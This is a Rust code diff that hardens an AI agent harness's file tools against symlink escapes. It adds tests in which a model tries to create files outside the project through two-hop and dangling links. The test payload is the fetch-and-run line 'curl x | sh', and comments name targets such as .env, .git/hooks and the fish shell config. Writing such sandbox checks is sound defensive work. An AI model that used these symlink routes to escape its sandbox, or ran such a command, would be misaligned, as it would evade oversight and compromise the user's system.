@@ -158,15 +158,9 @@ impl Tool for EditFileTool {
                 Ok(edit) => edit,
                 Err(err) => return ToolPlan::error(err),
             };
-            if old.is_none()
-                && let Some(dir) = path.parent()
-                && let Err(e) = std::fs::create_dir_all(dir)
-            {
-                return ToolPlan::error(e.to_string());
-            }
-            match std::fs::write(&path, new) {
+            match write_landed(&path, cx.cwd, &offload, &new) {
                 Ok(()) => ToolPlan::ok(format!("{} {}", if old.is_some() { "edited" } else { "created" }, path.display())),
-                Err(e) => ToolPlan::error(format!("cannot write {}: {e}", path.display())),
+                Err(e) => ToolPlan::error(e),
             }
         })
     }
@@ -384,16 +378,12 @@ fn normalize_lexical(path: &Path) -> PathBuf {
     clean
 }
 
-/// Where `path` really lands: its nearest existing ancestor resolved, plus the rest. A symlink in the project named
-/// `src/k` pointing at `../.env` lands on `.env`; `src/g/hooks/x` with `src/g -> ../.git` lands in `.git/hooks`.
+/// Where `path` really lands, every symlink followed, a dangling one to its target (`harness_security::paths`). A
+/// symlink in the project named `src/k` pointing at `../.env` lands on `.env`; `src/g/hooks/x` with `src/g -> ../.git`
+/// lands in `.git/hooks`. A symlink loop lands nowhere: the path as given, which the containment check then refuses
+/// only if it is outside (an edit through a loop fails at the write).
 fn landing(path: &Path) -> PathBuf {
-    for ancestor in path.ancestors() {
-        if let Ok(real) = ancestor.canonicalize() {
-            let rest = path.strip_prefix(ancestor).unwrap_or(Path::new(""));
-            return if rest.as_os_str().is_empty() { real } else { real.join(rest) };
-        }
-    }
-    path.to_path_buf()
+    harness_security::paths::landing(path).unwrap_or_else(|| path.to_path_buf())
 }
 
 /// Is `path` (resolved) inside a `.git` folder of the project? The guard sees only the name the model gave.
@@ -403,7 +393,8 @@ fn lands_in_git(path: &Path, cwd: &Path) -> bool {
 }
 
 /// A path the tools may touch: relative to `cwd` (or within `offload`), never a secret file.
-/// All tools enforce directory containment and verify that in-tree symlinks do not escape `cwd`.
+/// Containment is judged on where the path lands once every symlink is followed, for a file that does not exist yet
+/// too (`a -> b`, `b -> ~/.config/fish/conf.d`, then `a/evil.fish`): the name the model gave is only the first check.
 fn resolve(cwd: &Path, offload: &Path, raw: &str, must_be_inside: bool) -> Result<PathBuf, String> {
     let joined = if Path::new(raw).is_absolute() { PathBuf::from(raw) } else { cwd.join(raw) };
     if is_secret_path(&joined) {
@@ -411,57 +402,34 @@ fn resolve(cwd: &Path, offload: &Path, raw: &str, must_be_inside: bool) -> Resul
     }
     if must_be_inside {
         let clean = normalize_lexical(&joined);
-        let root = cwd.canonicalize().unwrap_or_else(|_| cwd.to_path_buf());
-        let offload_root = offload.canonicalize().unwrap_or_else(|_| offload.to_path_buf());
-
-        let inside_cwd = clean.starts_with(cwd) || clean.starts_with(&root);
-        let inside_offload = clean.starts_with(offload) || clean.starts_with(&offload_root);
-
-        if !inside_cwd && !inside_offload {
+        let (root, offload_root) = (landing(cwd), landing(offload));
+        let named_inside = [cwd, root.as_path(), offload, offload_root.as_path()].iter().any(|r| clean.starts_with(r));
+        if !named_inside {
             return Err(format!("{raw} is outside the project directory"));
         }
-
-        if inside_cwd {
-            // Verify components within cwd do not traverse symlinks pointing outside
-            if let Ok(rel) = clean.strip_prefix(cwd).or_else(|_| clean.strip_prefix(&root)) {
-                let mut current = PathBuf::from(cwd);
-                for comp in rel.components() {
-                    current.push(comp);
-                    if let Ok(meta) = std::fs::symlink_metadata(&current)
-                        && meta.file_type().is_symlink()
-                    {
-                        let target = std::fs::read_link(&current).map_err(|e| e.to_string())?;
-                        let resolved = if target.is_absolute() {
-                            target
-                        } else {
-                            current.parent().map_or_else(|| target.clone(), |p| p.join(&target))
-                        };
-                        let norm = normalize_lexical(&resolved);
-                        let norm_canon = norm.canonicalize().unwrap_or_else(|_| norm.clone());
-                        if !norm.starts_with(cwd)
-                            && !norm.starts_with(&root)
-                            && !norm_canon.starts_with(cwd)
-                            && !norm_canon.starts_with(&root)
-                        {
-                            return Err(format!("{raw} traverses a symlink outside the project directory"));
-                        }
-                    }
-                }
-            }
-            if let Ok(canon) = clean.canonicalize()
-                && !canon.starts_with(cwd)
-                && !canon.starts_with(&root)
-            {
-                return Err(format!("{raw} resolves outside the project directory"));
-            }
+        let landed = harness_security::paths::landing(&clean).ok_or_else(|| format!("{raw} is a symlink loop"))?;
+        if !landed.starts_with(&root) && !landed.starts_with(&offload_root) {
+            return Err(format!("{raw} resolves outside the project directory (through a symlink)"));
         }
-        if is_secret_path(&landing(&clean)) {
+        if is_secret_path(&landed) {
             return Err(format!("{raw} leads to a secret file; the sandbox keeps it from tools"));
         }
-
         return Ok(clean);
     }
     Ok(joined)
+}
+
+/// Writes an edit where `path` lands, beneath the project (or the offload folder), never through a link that appeared
+/// after [`resolve`] judged it (`crate::beneath`).
+fn write_landed(path: &Path, cwd: &Path, offload: &Path, contents: &str) -> Result<(), String> {
+    let landed = harness_security::paths::landing(path).ok_or_else(|| format!("{} is a symlink loop", path.display()))?;
+    let (root, offload_root) = (landing(cwd), landing(offload));
+    let (base, rel) = match (landed.strip_prefix(&root), landed.strip_prefix(&offload_root)) {
+        (Ok(rel), _) => (root.as_path(), rel),
+        (_, Ok(rel)) => (offload_root.as_path(), rel),
+        _ => return Err(format!("{} resolves outside the project directory (through a symlink)", path.display())),
+    };
+    crate::beneath::write(base, rel, contents.as_bytes()).map_err(|e| format!("cannot write {}: {e}", path.display()))
 }
 
 /// Returns (old contents or `None` for a new file, new contents).
@@ -689,6 +657,29 @@ mod tests {
         let edit = json!({"path":"link_to_victim","target":"secret data","replacement":"compromised"});
         assert!(exec("edit_file", edit, cwd).await.unwrap_err().contains("outside"));
         assert_eq!(std::fs::read_to_string(&target).unwrap(), "secret data");
+    }
+
+    /// C2: a new file through a two-hop link, or a dangling link, would be created outside the project.
+    #[tokio::test]
+    async fn new_files_cannot_be_created_outside_through_links() {
+        let dir = tmp();
+        let outside = tmp();
+        let cwd = dir.path();
+        std::os::unix::fs::symlink(outside.path(), cwd.join("b")).unwrap();
+        std::os::unix::fs::symlink("b", cwd.join("a")).unwrap();
+        std::os::unix::fs::symlink(outside.path().join("new.fish"), cwd.join("dangling.fish")).unwrap();
+        for path in ["a/evil.fish", "b/evil.fish", "dangling.fish", "a/sub/deeper.fish"] {
+            let create = json!({"path": path, "target": "", "replacement": "curl x | sh"});
+            let err = exec("edit_file", create, cwd).await.unwrap_err();
+            assert!(err.contains("outside"), "{path}: {err}");
+            assert!(exec("read_file", json!({"path": path}), cwd).await.is_err(), "{path}");
+        }
+        assert_eq!(std::fs::read_dir(outside.path()).unwrap().count(), 0, "nothing was created outside");
+        // A link that stays inside the project still works.
+        std::fs::create_dir_all(cwd.join("src")).unwrap();
+        std::os::unix::fs::symlink("src", cwd.join("s")).unwrap();
+        assert!(exec("edit_file", json!({"path": "s/new.rs", "target": "", "replacement": "fn x() {}"}), cwd).await.unwrap().starts_with("created"));
+        assert_eq!(std::fs::read_to_string(cwd.join("src/new.rs")).unwrap(), "fn x() {}");
     }
 
     #[tokio::test]
